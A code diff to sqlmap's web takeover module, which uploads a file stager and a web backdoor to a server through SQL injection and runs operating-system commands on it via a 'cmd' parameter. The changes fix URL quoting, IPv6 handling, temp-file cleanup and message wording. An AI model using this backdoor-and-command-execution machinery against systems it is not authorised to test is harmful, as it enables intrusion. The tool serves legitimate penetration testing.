@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -70,6 +70,7 @@ class Web(object):
         self.webBaseUrl = None
         self.webBackdoorUrl = None
         self.webBackdoorFilePath = None
+        self.webRunCmdFilePath = None
         self.webStagerUrl = None
         self.webStagerFilePath = None
         self.webDirectory = None
@@ -83,11 +84,18 @@ class Web(object):
         if not cmd:
             cmd = conf.osCmd
 
-        cmdUrl = "%s?cmd=%s" % (self.webBackdoorUrl, getUnicode(cmd))
-        page, _, _ = Request.getPage(url=cmdUrl, direct=True, silent=True, timeout=BACKDOOR_RUN_CMD_TIMEOUT)
+        cmdUrl = "%s?cmd=%s" % (self.webBackdoorUrl, _urllib.parse.quote(getBytes(cmd, unsafe=False), safe=""))
+
+        disableHtmlDecoding = kb.disableHtmlDecoding
+        kb.disableHtmlDecoding = True  # Note: command output is being printed as is
+
+        try:
+            page, _, _ = Request.getPage(url=cmdUrl, direct=True, silent=True, timeout=BACKDOOR_RUN_CMD_TIMEOUT)
+        finally:
+            kb.disableHtmlDecoding = disableHtmlDecoding
 
         if page is not None:
-            output = re.search(r"<pre>(.+?)</pre>", page, re.I | re.S)
+            output = re.search(r"<pre>(.+)</pre>", page, re.I | re.S)
 
             if output:
                 output = output.group(1)
@@ -142,7 +150,7 @@ class Web(object):
             else:
                 return True
         else:
-            logger.error("sqlmap hasn't got a web backdoor nor a web file stager for %s" % self.webPlatform)
+            logger.error("sqlmap has neither a web backdoor nor a web file stager for %s" % self.webPlatform)
             return False
 
     def _webFileInject(self, fileContent, fileName, directory):
@@ -306,7 +314,7 @@ class Web(object):
             self._webFileInject(stagerContent, stagerName, directory)
 
             for match in re.finditer('/', directory):
-                self.webBaseUrl = "%s://%s:%d%s/" % (conf.scheme, conf.hostname, conf.port, directory[match.start():].rstrip('/'))
+                self.webBaseUrl = "%s://%s:%d%s/" % (conf.scheme, ("[%s]" % conf.hostname) if conf.ipv6 else conf.hostname, conf.port, directory[match.start():].rstrip('/'))
                 self.webStagerUrl = _urllib.parse.urljoin(self.webBaseUrl, stagerName)
                 debugMsg = "trying to see if the file is accessible from '%s'" % self.webStagerUrl
                 logger.debug(debugMsg)
@@ -341,9 +349,10 @@ class Web(object):
                         f.write(_)
 
                     self.unionWriteFile(filename, self.webStagerFilePath, "text", forceCheck=True)
+                    os.remove(filename)
 
                     for match in re.finditer('/', directory):
-                        self.webBaseUrl = "%s://%s:%d%s/" % (conf.scheme, conf.hostname, conf.port, directory[match.start():].rstrip('/'))
+                        self.webBaseUrl = "%s://%s:%d%s/" % (conf.scheme, ("[%s]" % conf.hostname) if conf.ipv6 else conf.hostname, conf.port, directory[match.start():].rstrip('/'))
                         self.webStagerUrl = _urllib.parse.urljoin(self.webBaseUrl, stagerName)
 
                         debugMsg = "trying to see if the file is accessible from '%s'" % self.webStagerUrl
@@ -384,6 +393,7 @@ class Web(object):
                 _ = "tmpe%s.exe" % randomStr(lowercase=True)
                 if self.webUpload(backdoorName, backdoorDirectory, content=backdoorContent.replace(SHELL_WRITABLE_DIR_TAG, backdoorDirectory).replace(SHELL_RUNCMD_EXE_TAG, _)):
                     self.webUpload(_, backdoorDirectory, filepath=os.path.join(paths.SQLMAP_EXTRAS_PATH, "runcmd", "runcmd.exe_"))
+                    self.webRunCmdFilePath = posixpath.join(ntToPosixSlashes(backdoorDirectory), _)
                     self.webBackdoorUrl = "%s/Scripts/%s" % (self.webBaseUrl, backdoorName)
                     self.webDirectory = backdoorDirectory
                 else:
@@ -394,7 +404,7 @@ class Web(object):
                     warnMsg = "backdoor has not been successfully uploaded "
                     warnMsg += "through the file stager possibly because "
                     warnMsg += "the user running the web server process "
-                    warnMsg += "has not write privileges over the folder "
+                    warnMsg += "does not have write privileges on the folder "
                     warnMsg += "where the user running the DBMS process "
                     warnMsg += "was able to upload the file stager or "
                     warnMsg += "because the DBMS and web server sit on "
@@ -412,7 +422,7 @@ class Web(object):
                 self.webBackdoorUrl = posixpath.join(ntToPosixSlashes(self.webBaseUrl), backdoorName)
                 self.webDirectory = directory
 
-            self.webBackdoorFilePath = posixpath.join(ntToPosixSlashes(directory), backdoorName)
+            self.webBackdoorFilePath = posixpath.join(ntToPosixSlashes(self.webDirectory), backdoorName)  # Note: in case of ASP it's not the directory of the file stager
 
             testStr = "command execution test"
             output = self.webBackdoorRunCmd("echo %s" % testStr)
